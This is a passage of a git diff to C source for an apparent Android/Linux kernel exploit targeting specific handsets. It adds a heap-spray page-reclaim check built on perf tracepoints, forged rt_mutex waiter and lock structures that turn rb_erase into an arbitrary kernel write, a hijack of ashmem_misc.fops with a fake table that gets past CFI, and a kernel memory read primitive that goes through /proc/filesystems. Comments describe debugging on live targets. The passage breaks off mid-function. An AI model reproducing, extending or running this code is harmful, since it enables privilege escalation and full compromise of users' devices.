++#define FAKE_TASK_PI_WAITERS_OFF 0x08a8  /* &task->pi_waiters (add x8, x19, #0x8e8) */
++#define FAKE_TASK_PI_TOP_TASK_OFF 0x08b8 /* &task->pi_top_task (ldr x8, [x19, #2288]) */
+ #define FAKE_TASK_PI_BLOCKED_ON_OFF                                                      \
+   0x0900 /* &task->pi_blocked_on (ldr x27, [x19, #2304]) */
+ /* try_to_wake_up (0x12e7cc): state gate ldr x8,[x19,#0x18]; on_rq cmp #2 at
+@@ -339,9 +346,9 @@
+  * deref in the stamp panic).  Provide a real cpumask so a wake on fake_task
+  * cannot fault on cpus_ptr==NULL. */
+ #define FAKE_TASK_STATE_OFF 0x0018
+-#define FAKE_TASK_ON_RQ_OFF 0x04a4
+-#define FAKE_TASK_CPUS_PTR_OFF 0x04a8
+-#define CPU_POSSIBLE_MASK_OFF 0x03482e08ULL
++#define FAKE_TASK_ON_RQ_OFF 0x0464
++#define FAKE_TASK_CPUS_PTR_OFF 0x0468
++#define CPU_POSSIBLE_MASK_OFF tgt_off(TGT_CPU_POSSIBLE_MASK_OFF)
+ #define CPU_POSSIBLE_MASK (KIMAGE_TEXT_BASE + CPU_POSSIBLE_MASK_OFF)
+ 
+ /* ---- configfs buffer-private overlay offsets ----
+@@ -354,7 +361,7 @@
+  *   count 0 | pos 8 | page 16 | ops 24 | mutex 32..64 |
+  *   needs_read_fill 64 | read_in_progress 68 | write_in_progress 69 |
+  *   bin_buffer 72 | bin_buffer_size 80 | cb_max_size 84 | item 88 | owner 96
+- * The b0q values (80/88/96/100) are exactly +16 off — they made the write
++ * The b0q values (80/88/96/100) are exactly +16 off ? they made the write
+  * fall into the "grow the buffer" path, i.e. a silent no-op that still
+  * returned the byte count, which is why "cfi write ret=35" looked healthy
+  * while nothing was written. */
+@@ -384,11 +391,11 @@
+ #define PIPE_BUF_FLAG_CAN_MERGE 0x10
+ 
+ /* ---- file_operations offsets (v5.10 via GDB ptype, sizeof=288=0x120) ---- */
+-/* v5.10 has BOTH .read/.write AND .read_iter/.write_iter — all shifted by 8 vs v6.x */
++/* v5.10 has BOTH .read/.write AND .read_iter/.write_iter ? all shifted by 8 vs v6.x */
+ #define FOPS_OWNER_OFF 0x00
+ #define FOPS_LLSEEK_OFF 0x08
+-#define PANIC_ON_WARN_OFF 0x03482de4ULL
+-#define ASHMEM_MISC_OFF 0x03b02ab8ULL
++#define PANIC_ON_WARN_OFF tgt_off(TGT_PANIC_ON_WARN_OFF)
++#define ASHMEM_MISC_OFF tgt_off(TGT_ASHMEM_MISC_OFF)
+ #define FOPS_READ_OFF 0x10
+ #define FOPS_WRITE_OFF 0x18
+ #define FOPS_READ_ITER_OFF 0x20
+@@ -425,3 +432,6 @@
+   4 /* Differential mode: 4 certified collisions gives 1/(2048^3)=1/8.5B unique match */
+ 
+ #endif
++
++
++
+diff --git a/src/targets/WLZ-AN00/util.c b/src/targets/WLZ-AN00/util.c
+index 0216b96..38476f4 100644
+--- a/src/targets/WLZ-AN00/util.c
++++ b/src/targets/WLZ-AN00/util.c
+@@ -1,4 +1,11 @@
+ #include "common.h"
++#include <linux/perf_event.h>
++
++int g_log_sync;
++void log_sync(void) {
++  if (g_log_sync && g_logfile)
++    fsync(fileno(g_logfile));
++}
+ #include "kernelsnitch/kernelsnitch.h"
+ 
+ FILE *g_logfile = NULL;
+@@ -27,10 +34,113 @@ int last_skb_reclaim_want;
+ size_t last_skb_send_size;
+ uintptr_t last_leaked_mm;
+ 
++static int env_int_range(const char *name, int def, int min, int max);
++
+ static struct kernelsnitch_shared_state *ks;
+ static size_t mm_objs_per_slab;
+ static unsigned char *skb_buf;
+ 
++/* ---- unprivileged page audit via perf tracepoint counters ----------------
++ * perf_event_paranoid == -1 lets us open PERF_TYPE_TRACEPOINT counters for
++ * mm_page_alloc / mm_page_free and attach a tracepoint filter on the "pfn"
++ * field.  With the leaked mm_struct living in the direct map we can compute
++ * the target page's pfn and then observe, without any kernel read, whether
++ * that exact page was freed and later re-allocated by our skb reclaim spray.
++ * This is the device-side equivalent of the root-only kprobe verifier. */
++static int tp_page_audit_captured(void);
++static void tp_page_audit_end(void);
++
++static int g_tpa_alloc_fd = -1;
++static int g_tpa_free_fd = -1;
++static uintptr_t g_tpa_pfn;
++static long long g_tpa_alloc0, g_tpa_free0;
++
++static int tpa_open(int id, uintptr_t pfn) {
++  struct perf_event_attr attr;
++  char filter[64];
++  memset(&attr, 0, sizeof(attr));
++  attr.type = PERF_TYPE_TRACEPOINT;
++  attr.config = (unsigned long long)id;
++  attr.size = sizeof(attr);
++  attr.disabled = 1;
++  int fd = (int)syscall(SYS_perf_event_open, &attr, 0, -1, -1, 0);
++  if (fd < 0)
++    return -1;
++  snprintf(filter, sizeof(filter), "pfn == 0x%llx",
++           (unsigned long long)pfn);
++  if (ioctl(fd, PERF_EVENT_IOC_SET_FILTER, filter) != 0) {
++    close(fd);
++    return -1;
++  }
++  ioctl(fd, PERF_EVENT_IOC_RESET, 0);
++  ioctl(fd, PERF_EVENT_IOC_ENABLE, 0);
++  return fd;
++}
++
++static long long tpa_read(int fd) {
++  long long v = -1;
++  if (fd >= 0 && read(fd, &v, sizeof(v)) != sizeof(v))
++    v = -1;
++  return v;
++}
++
++static void tp_page_audit_begin(uintptr_t page_va) {
++  if (page_va < DIRECT_MAP_BASE || page_va >= DIRECT_MAP_END)
++    return;
++  if (g_tpa_alloc_fd >= 0 || g_tpa_free_fd >= 0)
++    tp_page_audit_end();
++  uintptr_t pfn = (page_va - DIRECT_MAP_BASE) >> PAGE_SHIFT;
++  int alloc_id = env_int_range("TP_MM_PAGE_ALLOC_ID", 254, 1, 1000000);
++  int free_id = env_int_range("TP_MM_PAGE_FREE_ID", 257, 1, 1000000);
++  g_tpa_pfn = pfn;
++  g_tpa_alloc_fd = tpa_open(alloc_id, pfn);
++  g_tpa_free_fd = tpa_open(free_id, pfn);
++  if (g_tpa_alloc_fd < 0 && g_tpa_free_fd < 0) {
++    pr_warning("tpaudit: perf tracepoint counters unavailable\n");
++    return;
++  }
++  g_tpa_alloc0 = tpa_read(g_tpa_alloc_fd);
++  g_tpa_free0 = tpa_read(g_tpa_free_fd);
++  pr_info("tpaudit begin page=%016zx pfn=%zx alloc_fd=%d free_fd=%d "
++          "alloc0=%lld free0=%lld\n",
++          page_va, pfn, g_tpa_alloc_fd, g_tpa_free_fd, g_tpa_alloc0,
++          g_tpa_free0);
++}
++
++static void tp_page_audit_log(const char *stage) {
++  if (g_tpa_alloc_fd < 0 && g_tpa_free_fd < 0)
++    return;
++  long long a = tpa_read(g_tpa_alloc_fd);
++  long long f = tpa_read(g_tpa_free_fd);
++  pr_info("tpaudit %s pfn=%zx alloc=%lld(+%lld) free=%lld(+%lld)\n", stage,
++          g_tpa_pfn, a, a - g_tpa_alloc0, f, f - g_tpa_free0);
++}
++
++/* 1 = captured (page was re-allocated after being freed), 0 = not captured,
++ * -1 = audit unavailable. */
++static int tp_page_audit_captured(void) {
++  if (g_tpa_alloc_fd < 0)
++    return -1;
++  long long a = tpa_read(g_tpa_alloc_fd);
++  if (a < 0)
++    return -1;
++  return (a - g_tpa_alloc0) >= 1;
++}
++
++static void tp_page_audit_end(void) {
++  if (g_tpa_alloc_fd >= 0) {
++    ioctl(g_tpa_alloc_fd, PERF_EVENT_IOC_DISABLE, 0);
++    close(g_tpa_alloc_fd);
++    g_tpa_alloc_fd = -1;
++  }
++  if (g_tpa_free_fd >= 0) {
++    ioctl(g_tpa_free_fd, PERF_EVENT_IOC_DISABLE, 0);
++    close(g_tpa_free_fd);
++    g_tpa_free_fd = -1;
++  }
++}
++
++
+ static int env_int_range(const char *name, int def, int min, int max) {
+   const char *arg = getenv(name);
+   char *end = NULL;
+@@ -329,8 +439,8 @@ uintptr_t p0_data_alias(uintptr_t image_addr) {
+  * which is only meaningful if the physical load address and memstart are
+  * known exactly.  On WLZ they are not (P0_KERNEL_PHYS_LOAD was inherited from
+  * b0q), and the linear map is additionally offset by
+- * memstart_offset_seed.  That produced targets like 0xffffffa559b82ac8 —
+- * unmapped — while the write itself went to 0xffffffe4c1b82ac8.  Once KASLR
++ * memstart_offset_seed.  That produced targets like 0xffffffa559b82ac8 ?
++ * unmapped ? while the write itself went to 0xffffffe4c1b82ac8.  Once KASLR
+  * is known there is exactly one correct answer, so keep both helpers on the
+  * image model. */
+ uintptr_t data_addr(uintptr_t image_addr) {
+@@ -364,16 +474,41 @@ void put32(unsigned char *p, size_t off, uint32_t value) {
+ }
+ 
+ void put_fake_fops_table(unsigned char *p, size_t off) {
++  /* CLEAN_FOPS: leave every slot NULL.  misc_open() then skips ->open and
++   * lseek() on the fd reports ESPIPE, which is an observable, non-crashing
++   * proof that ashmem_misc.fops was really swapped (no text offset needed). */
++  if (getenv("CLEAN_FOPS")) {
++    put64(p, off + FOPS_OWNER_OFF, 0);
++    pr_warning("CLEAN_FOPS: fake fops table left all-NULL\n");
++    return;
++  }
+   /* CONFIG_CFI_CLANG: every function pointer in the table MUST be the
+-   * canonical .cfi_jt jump-table entry — raw kallsyms addresses make the
++   * canonical .cfi_jt jump-table entry ? raw kallsyms addresses make the
+    * first indirect call (misc_open -> f_op->open) panic with
+    * "CFI failure" (observed on the live target).  Layout mimics the real
+    * ashmem_fops: owner NULL, .splice_read NULL, real ashmem_llseek.
+    * The table is never traversed as an rb node (rb_erase/rb_next only
+    * touch the fake waiter's own links), so live pointers are safe. */
+   put64(p, off + FOPS_OWNER_OFF, 0);
++  if (getenv("FAKE_FOPS_MIN")) {
++    /* Minimal hijack probe: every op slot NULL.  misc_open only calls
++     * fops->open when non-NULL, so the open path stays safe; a hijacked
++     * fd then fails read/write/ioctl with -EINVAL (VFS, no ->read and no
++     * ->read_iter), while an un-hijacked ashmem fd still reads EOF (0).
++     * This isolates "chain wrote fops" from "fake fops layout crash". */
++    for (unsigned i = 0; i < 0xF0; i += 8) put64(p, off + i, 0);
++    return;
++  }
+   put64(p, off + FOPS_LLSEEK_OFF, text_addr(ASHMEM_LLSEEK_JT));
+-  put64(p, off + FOPS_READ_OFF, text_addr(CONFIGFS_READ_FILE_JT));
++  if (getenv("FAKE_FOPS_NULL_READ")) {
++    /* Hijack detector: with both read and read_iter NULL, vfs_read on the
++     * hijacked fd returns -EINVAL, while an un-hijacked real ashmem fd
++     * returns 0 (ashmem_read_iter on a zero-size area).  No kernel memory
++     * is touched, so this probe is safe even when the blob is wrong. */
++    put64(p, off + FOPS_READ_OFF, 0);
++  } else {
++    put64(p, off + FOPS_READ_OFF, text_addr(CONFIGFS_READ_FILE_JT));
++  }
+   put64(p, off + FOPS_WRITE_OFF, text_addr(CONFIGFS_WRITE_BIN_FILE_JT));
+   put64(p, off + FOPS_READ_ITER_OFF, 0);
+   put64(p, off + FOPS_WRITE_ITER_OFF, 0);
+@@ -526,7 +661,7 @@ int clone_memfd(void) {
+  * test VM (root): a kprobe event fetches arbitrary kernel memory into the
+  * trace buffer (offsets from _text are parsed with kstrtol, so direct-map
+  * targets are reachable).  Everywhere else the verify is skipped and the
+- * flow proceeds unverified — the upstream device behaviour, relying on
++ * flow proceeds unverified ? the upstream device behaviour, relying on
+  * reclaim determinism and the downstream cfi-stage checks.
+  */
+ 
+@@ -750,7 +885,7 @@ static void prefill_order0_buddy(void) {
+  * reaches the head and is never captured.  The pile is released by
+  * order3_hold_end() AFTER the reclaim sends (the capture is secured by
+  * then); failure paths release it via cleanup_page_prepare_state(). */
+-#define ORDER3_HOLD_PAIRS_MAX 1600
++#define ORDER3_HOLD_PAIRS_MAX 4000
+ static int order3_hold_sv[ORDER3_HOLD_PAIRS_MAX][2];
+ static int order3_hold_pairs;
+ static int order3_hold_inited;
+@@ -803,7 +938,7 @@ static void order3_hold_begin(const struct msghdr *msg) {
+     if (free3 >= 0 && free3 <= target)
+       break;
+     int p = order3_hold_pairs;
+-    if (socketpair(AF_UNIX, SOCK_STREAM, 0, order3_hold_sv[p]) != 0)
++    if (socketpair(AF_UNIX, SOCK_STREAM | SOCK_CLOEXEC, 0, order3_hold_sv[p]) != 0)
+       break;
+     order3_hold_pairs++;
+     int sent = 0;
+@@ -903,17 +1038,77 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
+      * comes from the stamped stale waiter's OWN tree_entry during the
+      * chain walk's rt_mutex_dequeue(lock, waiter) (rtmutex.c step [7]):
+      * rb_erase_cached sees pc=fake_fops(RED), rb_right=0, rb_left=target
+-     * → rb_set_parent(child=target, parent=fake_fops) writes
++     * ? rb_set_parent(child=target, parent=fake_fops) writes
+      * *target = fake_fops.  Collateral: __rb_change_child stores `target`
+      * into fake_fops+0x08 (the "parent's" rb_right = fops .llseek slot),
+      * repaired later by repair_fake_fops_llseek().  Hence the page only
+      * needs: zeroed fake_lock, a detached fake_task, and the fops table. */
+     binwrite_target = payload_base + SCRATCH_OFF;
++
++    /* rb_erase(&fake_w0->pi_tree_entry) write words.
++     * Production: *ashmem_misc.fops = fake_fops (CFI route entry).
++     * Oracle:     *target = parent (WRITE_OFF / PARENT_OFF like the stamp). */
++    uintptr_t write_pc = fake_fops;
++    uintptr_t write_right = data_addr(ASHMEM_MISC_FOPS);
++    uintptr_t write_left = 0;
++    {
++      const char *pa = getenv("PARENT_ADDR");
++      const char *woff = getenv("WRITE_OFF");
++      if (pa && *pa) {
++        /* Arbitrary value write: *target = <absolute address>.  Used by the
++         * random/uuid ctl_table read port (write the target address into
++         * uuid_entry.data, then read /proc/sys/kernel/random/uuid).  The
++         * parent must be mapped and 8-byte aligned; the erase clobbers
++         * parent+8 as collateral (`__rb_change_child`). */
++        write_pc = (uintptr_t)strtoull(pa, NULL, 0);
++        if (woff && *woff)
++          write_right = (uintptr_t)kaslr_base + strtoull(woff, NULL, 0);
++        write_left = 0;
++      } else if (woff && *woff) {
++        uint64_t poff = 0x2a00;
++        const char *p2 = getenv("PARENT_OFF");
++        if (p2 && *p2) poff = strtoull(p2, NULL, 0);
++        write_pc = (uintptr_t)(payload_base + poff);
++        write_right = (uintptr_t)kaslr_base + strtoull(woff, NULL, 0);
++        write_left = 0;
++      }
++    }
++    pr_warning("exp64 fake_w0: pc=%016llx right=%016llx left=%016llx\n",
++               (unsigned long long)write_pc,
++               (unsigned long long)write_right,
++               (unsigned long long)write_left);
+     for (size_t chunk = 0; chunk < SKB_SEND_SIZE; chunk += ORDER3_SIZE) {
+       unsigned char *p = skb_buf + chunk + SKB_FRAG_BIAS;
+ 
+-      /* fake_lock: all zero — wait_lock free, no owner, empty tree
+-       * (memset above already zeroed it). */
++      /* fake_lock: wait_lock free, empty tree.  NOH port: give it a fake owner
++       * so the chain takes the [10] owner path instead of [9]'s
++       * wake_up_process(top_waiter->task) on a bogus waiter (Kirin 9000 panics
++       * there: NULL deref at +0x8 inside try_to_wake_up).  With owner==fake_task
++       * the walk grabs fake_task, sees pi_blocked_on==0 and returns cleanly. */
++      /* fake_lock: wire the waiters tree to the page-resident forgery
++       * (LIO wiring, required by this kernel's chain: it bails at
++       * +0x248 when lock->waiters.rb_leftmost == 0 and only reaches
++       * rb_erase when leftmost->lock == fake_lock). */
++      put32(p, LOCK_OFF + 0x00, 0); /* wait_lock free */
++      put64(p, LOCK_OFF + 0x08, fake_w0);        /* waiters.rb_node */
++      put64(p, LOCK_OFF + 0x10, fake_w0);        /* waiters.rb_leftmost */
++      put64(p, LOCK_OFF + 0x18, fake_task | 1);  /* owner | HAS_WAITERS */
++
++      /* fake_w0: forged top waiter whose pi_tree_entry rb_erase consumes.
++       * NOH rt_mutex_waiter layout: tree_entry 0x00, pi_tree_entry 0x18,
++       * task 0x30, lock 0x38, wake_state 0x40, prio 0x48, deadline 0x50. */
++      put64(p, W0_OFF + 0x00, 1); /* tree_entry.__rb_parent_color */
++      put64(p, W0_OFF + 0x08, 0);
++      put64(p, W0_OFF + 0x10, 0);
++      put64(p, W0_OFF + 0x18, write_pc);
++      put64(p, W0_OFF + 0x20, write_right);
++      put64(p, W0_OFF + 0x28, write_left);
++      put64(p, W0_OFF + 0x30, getenv("W0_TASK_FAKE") ? fake_task : text_addr(INIT_TASK)); /* waiter->task */
++      put64(p, W0_OFF + 0x38, fake_lock);            /* waiter->lock */
++      put32(p, W0_OFF + 0x40, (uint32_t)env_int_range("W0_QOS", 0, 0, 999)); /* qos/vendor field */
++      put32(p, W0_OFF + 0x44, (uint32_t)env_int_range("W0_FLAG", 0, 0, 999)); /* flag/wake_state */
++      put32(p, W0_OFF + 0x48, 0);                    /* tree prio */
++      put64(p, W0_OFF + 0x50, 0);                    /* tree deadline */
+ 
+       /* fake_task: detached (pi_waiters empty), sane prio/usage so the
+        * walk's try_to_wake_up(fake_task) bails on __state==0. */
+@@ -936,6 +1131,21 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
+       /* fops table; .llseek MUST be 0 (sacrificed by the rb write). */
+       put_fake_fops_table(p, FOPS_TABLE_OFF);
+       put64(p, FOPS_TABLE_OFF + FOPS_LLSEEK_OFF, 0);
++
++      /* READ_PRIM: fake file_system_type at page offset 0x2800 (>=0xe80 so it lands in the frag page).  name points at
++       * the kernel address we want /proc/filesystems to print. */
++      if (getenv("READ_PRIM")) {
++        uint64_t toff = 0x2e16d94ULL; /* linux_banner (local Kirin990 kallsyms) */
++        const char *t = getenv("READ_TARGET_OFF");
++        if (t && *t) {
++          toff = strtoull(t, NULL, 0);
++        }
++        put64(p, 0x2800, (uint64_t)kaslr_base + toff); /* name */
++        put32(p, 0x2808, 0);                           /* fs_flags: nodev */
++        put64(p, 0x2838, 0);                           /* next = NULL */
++        pr_warning("READ_PRIM fake fs name=%016llx\n",
++                   (unsigned long long)((uint64_t)kaslr_base + toff));
++      }
+     }
+     return 1;
+   }
+@@ -965,7 +1175,7 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
+ #endif
+ 
+   /* FOPS mode: one-child rb_erase at pi_tree_entry writes fake_fops to
+-   * ASHMEM_MISC_FOPS:  parent = ASHMEM_MISC_FOPS-8 → __rb_change_child()
++   * ASHMEM_MISC_FOPS:  parent = ASHMEM_MISC_FOPS-8 ? __rb_change_child()
+    * stores the child (fake_fops) into parent->rb_right (= target).
+    * color MUST be RED (0): a BLACK erased node would make __rb_erase_color
+    * walk ashmem_misc/fake_fops as rb nodes (rotate/recolor garbage).
+@@ -974,14 +1184,14 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
+    *  - rb_left=fake_fops / rb_right=0: rb_erase takes the one-child path
+    *    with child=fake_fops (the write value).  rb_next(fake_w0) then has
+    *    rb_right==0 and walks UP to parent=ASHMEM_MISC_FOPS-8, returning it
+-   *    as the new cached leftmost — it never descends into the fops table.
++   *    as the new cached leftmost ? it never descends into the fops table.
+    *  - fake_task->pi_waiters.rb_node stays NULL (detached root, see below),
+    *    so the post-write rt_mutex_enqueue_pi(stale) inserts into an EMPTY
+-   *    tree: parent==NULL → node colored BLACK → break.  Zero fixup
+-   *    iterations, zero recolors/rotations touching the fops table —
++   *    tree: parent==NULL ? node colored BLACK ? break.  Zero fixup
++   *    iterations, zero recolors/rotations touching the fops table ?
+    *    .owner survives as fake_w0|1 and try_module_get() at open() passes
+    *    (a fixup recolor to (fake_w0+0x18)|1 made module->state read the
+-   *    pi_tree_entry self-pointer → ENODEV, observed on the live target). */
++   *    pi_tree_entry self-pointer ? ENODEV, observed on the live target). */
+   uintptr_t write_pc = (data_addr(ASHMEM_MISC_FOPS) - 8); /* color=RED */
+   uintptr_t write_right = 0;
+   uintptr_t write_left = fake_fops;
+@@ -1043,11 +1253,11 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
+        * points at the fake waiter.  rb_erase_cached() still runs rb_next +
+        * rb_erase on it (node links are self-contained: parent = ASHMEM_MISC
+        * _FOPS-8, rb_left = fake_fops), so the rb_write lands, but the tree
+-       * itself stays EMPTY — the post-write rt_mutex_enqueue_pi() then
++       * itself stays EMPTY ? the post-write rt_mutex_enqueue_pi() then
+        * inserts the stale waiter as root with parent==NULL, i.e. ZERO
+        * rb_insert_color fixup iterations that would otherwise recolor/
+        * rotate the fake fops table (its .owner got clobbered to
+-       * (fake_w0+0x18)|1 → try_module_get failure → ENODEV at open). */
++       * (fake_w0+0x18)|1 ? try_module_get failure ? ENODEV at open). */
+       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF, 0);
+       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08,
+             fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
+@@ -1076,6 +1286,8 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
+   return 1;
+ }
+ 
++void release_mem_hog(void);
++
+ uintptr_t prepare_kernel_page(int payload_mode) {
+   reclaim_batch_next(); /* never close the previous batch: see reclaim_sv */
+   mm_objs_per_slab = ORDER3_SIZE / MM_STRUCT_SZ;
+@@ -1128,7 +1340,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+   }
+   /* Kill the prepare children early too: their mm_structs must be
+    * pinned solely by the memfds (refcount 1) so that closing a
+-   * prepare memfd below actually frees the mm_struct — the v5.10
++   * prepare memfd below actually frees the mm_struct ? the v5.10
+    * cpu_partial drain before close(memfd_leak) depends on it. */
+   for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
+     kill_child(prepare_ctx.childs[i]);
+@@ -1162,6 +1374,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+ 
+   uintptr_t base = leaked & ~(ORDER3_SIZE - 1);
+   last_leaked_mm = leaked;
++  tp_page_audit_begin(base);
+   pr_info("mm leaked=%016zx base=%016zx object_index=%zu\n", leaked, base,
+           (leaked - base) / MM_STRUCT_SZ);
+   if (!prepare_skb_payload(base, payload_mode)) {
+@@ -1180,7 +1393,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+   }
+ 
+   if (oppo_teardown) {
+-    SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, reclaim_sv[rb_cur][0]));
++    SYSCHK(socketpair(AF_UNIX, SOCK_STREAM | SOCK_CLOEXEC, 0, reclaim_sv[rb_cur][0]));
+     int sndbuf = 1 << 20;
+     setsockopt(reclaim_sv[rb_cur][0][0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
+     int reclaim_flags = fcntl(reclaim_sv[rb_cur][0][0], F_GETFL, 0);
+@@ -1191,7 +1404,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+     init_reclaim_sv();
+     int sndbuf = 1 << 20;
+     for (int p = 0; p < SKB_RECLAIM_PAIRS; p++) {
+-      SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, reclaim_sv[rb_cur][p]));
++      SYSCHK(socketpair(AF_UNIX, SOCK_STREAM | SOCK_CLOEXEC, 0, reclaim_sv[rb_cur][p]));
+       setsockopt(reclaim_sv[rb_cur][p][0], SOL_SOCKET, SO_SNDBUF, &sndbuf,
+                  sizeof(sndbuf));
+       int reclaim_flags = fcntl(reclaim_sv[rb_cur][p][1], F_GETFL, 0);
+@@ -1271,7 +1484,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+    * partial list and discards it.  Draining BEFORE the close (the
+    * earlier reorder) unfreezes the slab while it still holds its one
+    * live object, so the slab is parked on the node partial list and the
+-   * final free never discards — the page never reaches buddy
++   * final free never discards ? the page never reaches buddy
+    * (GDB-verified on b0q: zero discard_slab hits).
+    * ---------------------------------------------------------------- */
+   if (!oppo_teardown)
+@@ -1301,11 +1514,13 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+ 
+   /* Step 1: close the leaked mm_struct.  The pre/post closes above left
+    * the leak slab FROZEN on this CPU's SLUB cpu_partial list with
+-   * inuse=1, so this last free takes the FREE_FROZEN path — the slab
++   * inuse=1, so this last free takes the FREE_FROZEN path ? the slab
+    * drops to inuse=0 but is NOT discarded (v5.10 never discards a
+    * frozen slab from __slab_free). */
++  tp_page_audit_log("pre-leak-close");
+   SYSCHK(close(memfd_leak));
+   memfd_leak = -1;
++  tp_page_audit_log("leak-closed");
+   track_mm_page(base, "leak-closed");
+ 
+   /* Order-0 prefill must land AFTER the leak close and BEFORE the drain
+@@ -1318,6 +1533,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+    * short when the drain below discards the leak page (see order3_hold_begin). */
+   if (!oppo_teardown)
+     order3_hold_begin(&msg);
++  tp_page_audit_log("absorb");
+ 
+   /* Step 2: late drain.  Free one object from each still-full
+    * prepare_ctx slab (stride = objects/slab) so put_cpu_partial(drain=1)
+@@ -1325,11 +1541,11 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+    * unfreeze_partials AFTER the leak slab is empty.  The frozen+empty
+    * leak slab then moves to the NODE partial list where
+    * discard_slab() fires (inuse==0 && nr_partial >= min_partial(5))
+-   * and its order-3 page lands on buddy free_area[3] — exactly the
++   * and its order-3 page lands on buddy free_area[3] ? exactly the
+    * upstream (S25U) ordering; the earlier drain-first reorder left the
+    * leak slab stranded frozen+empty (GDB-verified: zero discard_slab
+    * hits, page never reaches buddy).
+-   * No mm_struct allocation may happen between step 1 and the sends —
++   * No mm_struct allocation may happen between step 1 and the sends ?
+    * a fresh mm alloc could reactivate the leak slab as cpu_slab. */
+   if (!oppo_teardown) {
+     for (size_t i = 0; i < prepare_ctx.mm_cnt; i += mm_objs_per_slab) {
+@@ -1339,6 +1555,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+       }
+     }
+   }
++  tp_page_audit_log("drained");
+   /* NO track_mm_page("drained") here: the call's tracefs open does a zeroed
+    * order-3 kmalloc that steals the just-discarded leak page before the
+    * sends can capture it (see use_mm_track).  The drained-state read is
+@@ -1350,11 +1567,11 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+ 
+   /* Hold-all (default, IonStackQuest3 semantics): every reclaim skb stays
+    * QUEUED on its pair through the cfi/pipe stages, so every order-3 page
+-   * the sends captured — the leak page among them — keeps its payload until
++   * the sends captured ? the leak page among them ? keeps its payload until
+    * close_reclaim_sockets() at the next prepare.  The old drain-cycling
+    * (SKB_DRAIN_SENDS=1) freed each skb right after receipt and pinned only
+    * one final head page; with b0q's tail-insert/shuffle buddy frees the
+-   * leak page usually sat mid-list and was never captured — the payload
++   * leak page usually sat mid-list and was never captured ? the payload
+    * never landed, the page was recycled as live mm_structs by the exp64
+    * child's own fork/exec churn, and the stale misc.fops then crashed
+    * misc_open (GDB-verified 2026-08-07: 10/10 attempts missed, die at
+@@ -1363,7 +1580,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+   int drain_sends = env_flag("SKB_DRAIN_SENDS", 0);
+   int reclaim_want =
+       env_int_range("PAGE_RECLAIM_SENDS",
+-                    drain_sends ? SKB_RECLAIM_SENDS : SKB_RECLAIM_PAIRS * 3, 1, 64);
++                    drain_sends ? SKB_RECLAIM_SENDS : SKB_RECLAIM_PAIRS * 3, 1, 256);
+   last_skb_reclaim_want = reclaim_want;
+   int skb_sent = 0;
+   if (oppo_teardown) {
+@@ -1401,7 +1618,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+     }
+   } else {
+     /* Hold-all: queue each skb undrained.  Round-robin over the pairs;
+-     * a full pair reports EAGAIN (MSG_DONTWAIT) — the pairs fill evenly,
++     * a full pair reports EAGAIN (MSG_DONTWAIT) ? the pairs fill evenly,
+      * so the first failure means every pair is at capacity. */
+     for (int i = 0; i < reclaim_want; i++) {
+       int pair = i % SKB_RECLAIM_PAIRS;
+@@ -1412,12 +1629,22 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+     }
+   }
+   page_reclaim_trace_end();
++  tp_page_audit_log("sent");
++
++  /* Capture gate: the perf-tracepoint audit above is an unprivileged,
++   * per-run proof that the leaked order-3 slab page was discarded by
++   * SLUB and then re-allocated by the skb reclaim spray.  Only a
++   * captured page carries our fake payload, so an uncaptured run is
++   * guaranteed to fail (or crash) later - abort it cleanly and let
++   * the supervisor retry. */
++  { int cap = tp_page_audit_captured(); if (cap == 0) { pr_warning("tpaudit: leaked page not captured; aborting attempt\n"); tp_page_audit_end(); kernelsnitch_cleanup(ks); ks = NULL; abort_prepare_kernel_page(); return 0; } if (cap > 0) pr_info("tpaudit: capture verified, payload page is ours\n"); }
+   last_skb_reclaim_sent = skb_sent;
++  log_mm_slabinfo("after-reclaim");
+ 
+   /* Stability hold (drain-cycling mode only): leave one payload skb queued
+    * (undrained) so the reclaimed page_base stays allocated through the
+    * pselect/cfi/pipe stages.  Without this the page floats in the buddy
+-   * allocator and the pipe prepare child's sprays reclaim it — clobbering
++   * allocator and the pipe prepare child's sprays reclaim it ? clobbering
+    * the fake fops table (arb-r/w then reads 0, or CFI panics on close).
+    * The send re-sprays the same payload, so page_base keeps valid contents.
+    * Hold-all mode needs no separate hold: every queued skb is a hold. */
+@@ -1436,6 +1663,7 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+    * at the next round's order3_hold_begin(). */
+   if (!oppo_teardown)
+     order3_hold_end();
++  tp_page_audit_log("hold-end");
+   track_mm_page(base, "drained"); /* post-capture: can only steal a */
+   track_mm_page(base, "sent");    /* harmless split-remainder page   */
+ 
+@@ -1468,13 +1696,62 @@ uintptr_t prepare_kernel_page(int payload_mode) {
+   return base;
+ }
+ 
++/* Optional pre-leak memory hog.  Touching anonymous pages forces the buddy
++ * allocator to split order-3 blocks for order-0 demand, which shortens
++ * free_area[3]; the discarded leak page then sits near the head of the list
++ * and the absorb spray can capture it.  The mapping is held for the lifetime
++ * of the process (released implicitly on exit). */
++static void *g_mem_hog;
++static void maybe_hog_memory(void) {
++  static int done;
++  if (done)
++    return;
++  done = 1;
++  int mb = env_int_range("HOG_MB", 0, 0, 6144);
++  if (mb <= 0)
++    return;
